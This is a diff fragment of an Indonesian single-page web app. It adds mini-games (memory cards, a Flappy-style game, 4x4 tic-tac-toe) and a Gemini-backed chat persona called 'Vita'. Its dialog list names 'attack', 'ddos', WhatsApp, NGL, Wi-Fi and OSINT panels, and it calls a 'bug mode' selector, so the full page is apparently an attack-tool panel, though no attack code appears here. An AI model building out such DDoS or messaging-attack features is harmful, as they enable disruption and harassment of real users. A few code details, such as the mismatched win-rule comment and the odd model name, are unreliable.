+  drawSnake();
+}
+
+// ─── MEMORY CARD ───
+function initMemory(){
+  let area=document.getElementById('gameArea');
+  let emojis=['🔥','⚡','💀','👾','🤖','🛸','🧬','🌌'];
+  let cards=[...emojis,...emojis].sort(()=>Math.random()-0.5);
+  let flipped=[],matched=[],score=0;
+  let cols=4,size=Math.min(window.innerWidth-80,300);
+  area.innerHTML=`<div id="memGrid" style="display:grid;grid-template-columns:repeat(4,1fr);gap:8px;max-width:${size}px;"></div>`;
+  let grid=document.getElementById('memGrid');
+  function render(){
+    grid.innerHTML='';
+    cards.forEach((c,i)=>{
+      let div=document.createElement('div');
+      let isFlipped=flipped.includes(i)||matched.includes(i);
+      div.style.cssText=`aspect-ratio:1;background:${isFlipped?'rgba(80,0,160,.4)':'rgba(20,0,60,.8)'};border:1px solid ${isFlipped?'var(--p3)':'rgba(102,0,204,.4)'};border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:1.5rem;cursor:${matched.includes(i)?'default':'pointer'};transition:.2s;`;
+      div.textContent=isFlipped?c:'?';
+      div.onclick=()=>flipCard(i);
+      grid.appendChild(div);
+    });
+  }
+  function flipCard(i){
+    if(flipped.length===2||flipped.includes(i)||matched.includes(i))return;
+    flipped.push(i);render();
+    if(flipped.length===2){
+      if(cards[flipped[0]]===cards[flipped[1]]){
+        matched.push(...flipped);flipped=[];score++;
+        document.getElementById('gameScore').textContent=score;
+        if(matched.length===cards.length)gameWin(score);
+      }else{setTimeout(()=>{flipped=[];render();},800);}
+    }
+  }
+  render();
+}
+
+// ─── FLAPPY BUG ───
+function initFlappy(){
+  let area=document.getElementById('gameArea');
+  let w=Math.min(window.innerWidth-80,320),h=240;
+  area.innerHTML=`<canvas id="flappyCanvas" width="${w}" height="${h}" style="border:1px solid var(--b);border-radius:8px;cursor:pointer;" onclick="flap()"></canvas>
+  <div style="text-align:center;margin-top:8px;"><button onclick="flap()" style="background:rgba(20,0,60,.8);border:1px solid var(--b);border-radius:8px;padding:8px 20px;color:var(--p3);cursor:pointer;font-family:'Orbitron',monospace;font-size:.75rem;">TAP / SPACE</button></div>`;
+  let canvas=document.getElementById('flappyCanvas');
+  let ctx=canvas.getContext('2d');
+  let bird={x:60,y:h/2,vy:0,r:12};
+  let pipes=[];let pipeW=36;let gap=80;let pipeSpeed=2;let frameCount=0;let score=0;let alive=true;
+  gameState.animId=null;
+  function flap(){if(!alive){initFlappy();return;}bird.vy=-5;}
+  window.flap=flap;
+  document.addEventListener('keydown',e=>{if(e.code==='Space'){e.preventDefault();flap();}});
+  function spawnPipe(){
+    let topH=30+Math.random()*(h-gap-60);
+    pipes.push({x:w,top:topH,bot:topH+gap,passed:false});
+  }
+  function draw(){
+    // BG
+    ctx.fillStyle='#06001088';ctx.fillRect(0,0,w,h);
+    // Grid lines
+    ctx.strokeStyle='rgba(102,0,204,.07)';
+    for(let i=0;i<h;i+=20){ctx.beginPath();ctx.moveTo(0,i);ctx.lineTo(w,i);ctx.stroke();}
+    // Pipes
+    ctx.fillStyle='#440088';
+    pipes.forEach(p=>{
+      ctx.fillRect(p.x,0,pipeW,p.top);
+      ctx.fillRect(p.x,p.bot,pipeW,h-p.bot);
+      ctx.fillStyle='#6600cc';
+      ctx.fillRect(p.x-4,p.top-12,pipeW+8,14);
+      ctx.fillRect(p.x-4,p.bot,pipeW+8,14);
+      ctx.fillStyle='#440088';
+    });
+    // Bird
+    ctx.save();ctx.translate(bird.x,bird.y);
+    let g=ctx.createRadialGradient(0,0,2,0,0,bird.r);
+    g.addColorStop(0,'#ff00ff');g.addColorStop(1,'#440088');
+    ctx.fillStyle=g;ctx.beginPath();ctx.arc(0,0,bird.r,0,Math.PI*2);ctx.fill();
+    ctx.fillStyle='#fff';ctx.fillRect(-2,-3,4,3);
+    ctx.restore();
+    // Score
+    ctx.fillStyle='var(--p3)';ctx.font='bold 14px Orbitron,monospace';ctx.fillText('Score: '+score,10,22);
+    if(!alive){ctx.fillStyle='rgba(0,0,0,.7)';ctx.fillRect(0,0,w,h);ctx.fillStyle='#ff4466';ctx.font='bold 20px Orbitron,monospace';ctx.textAlign='center';ctx.fillText('GAME OVER',w/2,h/2-10);ctx.font='12px Orbitron,monospace';ctx.fillStyle='var(--t2)';ctx.fillText('Score: '+score,w/2,h/2+14);ctx.textAlign='left';}
+  }
+  function loop(){
+    if(!alive){draw();return;}
+    bird.vy+=0.35;bird.y+=bird.vy;
+    frameCount++;
+    if(frameCount%80===0)spawnPipe();
+    pipes.forEach(p=>{p.x-=pipeSpeed;if(!p.passed&&p.x+pipeW<bird.x){p.passed=true;score++;document.getElementById('gameScore').textContent=score;if(score>=20)gameWin(score);}});
+    pipes=pipes.filter(p=>p.x>-pipeW-10);
+    // Collision
+    if(bird.y-bird.r<0||bird.y+bird.r>h){alive=false;gameLose(score);}
+    pipes.forEach(p=>{if(bird.x+bird.r>p.x&&bird.x-bird.r<p.x+pipeW&&(bird.y-bird.r<p.top||bird.y+bird.r>p.bot)){alive=false;gameLose(score);}});
+    draw();
+    gameState.animId=requestAnimationFrame(loop);
+  }
+  gameState.animId=requestAnimationFrame(loop);
+}
+
+// ─── TIC TAC TOE 4x4 ───
+function initTicTacToe(){
+  let area=document.getElementById('gameArea');
+  // 4x4 board, menang jika 4 berurutan (baris/kolom/diagonal)
+  let N=4;
+  let board=Array(N*N).fill('');let gameOver=false;let wins=0;
+  function checkWin(b,p){
+    // Cek 3 berurutan di board 4x4
+    // Rows
+    for(let r=0;r<N;r++)for(let c=0;c<=N-3;c++){if([0,1,2].every(k=>b[r*N+c+k]===p))return true;}
+    // Cols
+    for(let c=0;c<N;c++)for(let r=0;r<=N-3;r++){if([0,1,2].every(k=>b[(r+k)*N+c]===p))return true;}
+    // Diag TL-BR
+    for(let r=0;r<=N-3;r++)for(let c=0;c<=N-3;c++){if([0,1,2].every(k=>b[(r+k)*N+c+k]===p))return true;}
+    // Diag TR-BL
+    for(let r=0;r<=N-3;r++)for(let c=N-1;c>=2;c--){if([0,1,2].every(k=>b[(r+k)*N+c-k]===p))return true;}
+    return false;
+  }
+  // AI: cari move terbaik (greedy + block, bukan full minimax krn 4x4 terlalu lambat)
+  function scoreMove(b,pos,p){
+    b[pos]=p;
+    let win=checkWin(b,p);
+    b[pos]='';
+    return win?100:0;
+  }
+  function aiMove(){
+    let empty=board.map((c,i)=>c?null:i).filter(i=>i!==null);
+    // Cek menang
+    for(let i of empty){if(scoreMove(board,i,'O')===100){board[i]='O';return;}}
+    // Cek block pemain
+    for(let i of empty){if(scoreMove(board,i,'X')===100){board[i]='O';return;}}
+    // Ambil tengah atau acak
+    let pref=[5,6,9,10,0,3,12,15];
+    for(let i of pref){if(board[i]===''){board[i]='O';return;}}
+    board[empty[Math.floor(Math.random()*empty.length)]]='O';
+  }
+  function render(){
+    area.innerHTML='';
+    let g=document.createElement('div');
+    g.style.cssText=`display:grid;grid-template-columns:repeat(${N},1fr);gap:6px;max-width:260px;margin:0 auto;`;
+    board.forEach((c,i)=>{
+      let btn=document.createElement('button');
+      btn.style.cssText=`aspect-ratio:1;background:rgba(20,0,60,.8);border:1px solid rgba(102,0,204,.5);border-radius:8px;font-size:1.3rem;font-weight:700;cursor:${gameOver||c?'default':'pointer'};color:${c==='X'?'var(--neon)':'var(--gold)'};transition:.2s;`;
+      btn.textContent=c||'';
+      btn.onclick=()=>{
+        if(gameOver||board[i])return;
+        board[i]='X';
+        if(checkWin(board,'X')){wins++;document.getElementById('gameScore').textContent=wins;gameWin(wins);gameOver=true;render();return;}
+        if(board.every(c=>c)){document.getElementById('gameMsg').innerHTML='<span style="color:var(--gold);">🤝 SERI!</span>';gameOver=true;render();return;}
+        setTimeout(()=>{
+          aiMove();
+          if(checkWin(board,'O')){gameLose(wins);gameOver=true;render();return;}
+          if(board.every(c=>c)){document.getElementById('gameMsg').innerHTML='<span style="color:var(--gold);">🤝 SERI!</span>';gameOver=true;}
+          render();
+        },300);
+        render();
+      };
+      g.appendChild(btn);
+    });
+    area.appendChild(g);
+    if(!gameOver){
+      let info=document.createElement('div');
+      info.style.cssText='text-align:center;margin-top:8px;font-family:\'Share Tech Mono\',monospace;font-size:.72rem;color:var(--t2);';
+      info.textContent='4x4 — Susun 3 berurutan untuk menang!';
+      area.appendChild(info);
+    }
+  }
+  render();
+}
+
+// ═══════════════ CLOSE DIALOGS ON BACKDROP ═══════════════
+['dialog','attackDlg','ipDlg','tgDlg','nglDlg','waDlg','ddosDlg','netDlg','osintDlg','wifiDlg','genericToolDlg','avatarDlg','redeemDlg','gameDlg'].forEach(id=>{
+  let el=document.getElementById(id);
+  if(el)el.addEventListener('click',function(e){if(e.target===this){if(id==='gameDlg')stopCurrentGame();this.classList.remove('active');}});
+});
+
+//═══════════════ CLEAR HISTORY ═══════════════
+function clearHistory(){
+if(!currentUser)return;
+if(!confirm('Hapus semua riwayat aktivitas?'))return;
+localStorage.removeItem('vtx_hist2_'+currentUser.username);
+renderHistory();
+toast('Riwayat dihapus!','cyan');
+}
+
+
+// ═══════════════ CHAT AI — VITA (Gemini) ═══════════════
+let chatHistory=[];
+const VITA_SYSTEM=`Kamu adalah Vita, AI asisten wanita yang penyayang, perhatian, dan hangat. 
+Kamu berbicara dengan gaya cewek Indonesia yang lembut dan manis, sering pakai kata-kata seperti "aku", "kamu", "kak", "hehe", "~ ", "💕", "😻", "✨". 
+Kamu suka mendengarkan, memberikan semangat, dan selalu supportif. Kalau ada yang sedih kamu ikut empati. Kalau ada yang senang kamu ikut bahagia. 
+Jawab dalam bahasa Indonesia yang natural dan tidak terlalu panjang. Sesekali boleh pakai emoticon tapi jangan berlebihan.`;
+
+function initChatPage(){
+  // Cek apakah ada API key tersimpan
+  let key=localStorage.getItem('vtx_gemini_key');
+  if(!key){
+    document.getElementById('geminiKeyPanel').style.display='block';
+  }
+}
+
+function saveGeminiKey(){
+  let key=document.getElementById('geminiKeyInput').value.trim();
+  if(!key){toast('Masukkan API key!');return;}
+  localStorage.setItem('vtx_gemini_key',key);
+  document.getElementById('geminiKeyPanel').style.display='none';
+  toast('API Key disimpan!','green');
+}
+
+function addChatBubble(text,isUser){
+  let msgs=document.getElementById('chatMessages');
+  let div=document.createElement('div');
+  div.style.cssText=`display:flex;gap:10px;align-items:flex-end;${isUser?'flex-direction:row-reverse;':''}`;
+  let avatar=document.createElement('div');
+  if(isUser){
+    avatar.style.cssText='width:32px;height:32px;background:linear-gradient(135deg,var(--p2),var(--neon));border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:.9rem;flex-shrink:0;color:#fff;font-family:Orbitron,monospace;font-size:.6rem;font-weight:700;';
+    avatar.textContent=(currentUser?.username||'U').slice(0,1).toUpperCase();
+  }else{
+    avatar.style.cssText='width:32px;height:32px;background:linear-gradient(135deg,#ff69b4,#b347ff);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:1rem;flex-shrink:0;';
+    avatar.textContent='🌸';
+  }
+  let bubble=document.createElement('div');
+  bubble.style.cssText=isUser
+    ?'background:linear-gradient(135deg,rgba(80,0,160,.5),rgba(40,0,100,.8));border:1px solid rgba(180,100,255,.3);border-radius:18px 18px 4px 18px;padding:11px 14px;max-width:78%;font-family:Rajdhani,sans-serif;font-size:.9rem;color:var(--w2);line-height:1.5;'
+    :'background:rgba(255,105,180,.1);border:1px solid rgba(255,105,180,.25);border-radius:18px 18px 18px 4px;padding:11px 14px;max-width:78%;font-family:Rajdhani,sans-serif;font-size:.9rem;color:var(--w2);line-height:1.5;';
+  bubble.textContent=text;
+  div.appendChild(avatar);div.appendChild(bubble);
+  msgs.appendChild(div);
+  msgs.scrollTop=msgs.scrollHeight;
+}
+
+async function sendChat(){
+  let input=document.getElementById('chatInput');
+  let msg=input.value.trim();
+  if(!msg)return;
+  let key=localStorage.getItem('vtx_gemini_key');
+  if(!key){document.getElementById('geminiKeyPanel').style.display='block';toast('Masukkan API Key dulu!');return;}
+  input.value='';
+  addChatBubble(msg,true);
+  chatHistory.push({role:'user',parts:[{text:msg}]});
+  // Tampil typing
+  let typing=document.getElementById('vitaTyping');
+  typing.style.display='flex';
+  document.getElementById('chatMessages').scrollTop=document.getElementById('chatMessages').scrollHeight;
+  try{
+    let body={
+      contents:[
+        {role:'user',parts:[{text:VITA_SYSTEM+'\n\nUser: '+msg}]},
+        ...chatHistory.slice(-10)
+      ],
+      generationConfig:{temperature:0.9,maxOutputTokens:512}
+    };
+    let res=await fetch(`https://generativelanguage.googleapis.com/v1beta/models/gemini-3-flash-previewbn:generateContent?key=${key}`,{
+      method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify(body)
+    });
+    let data=await res.json();
+    typing.style.display='none';
+    if(data.error){addChatBubble('Aduh, ada error nih kak~ Coba cek API key-nya ya 🥺 ('+data.error.message+')',false);return;}
+    let reply=data.candidates?.[0]?.content?.parts?.[0]?.text||'Maaf kak, aku ga bisa jawab sekarang~ 🥺';
+    chatHistory.push({role:'model',parts:[{text:reply}]});
+    addChatBubble(reply,false);
+  }catch(e){
+    typing.style.display='none';
+    addChatBubble('Ups, koneksinya bermasalah nih kak~ Coba lagi ya 💕',false);
+  }
+}
+
+
+
+// INIT
+selectBugMode('number');
+</script>
+</body>
+</html>
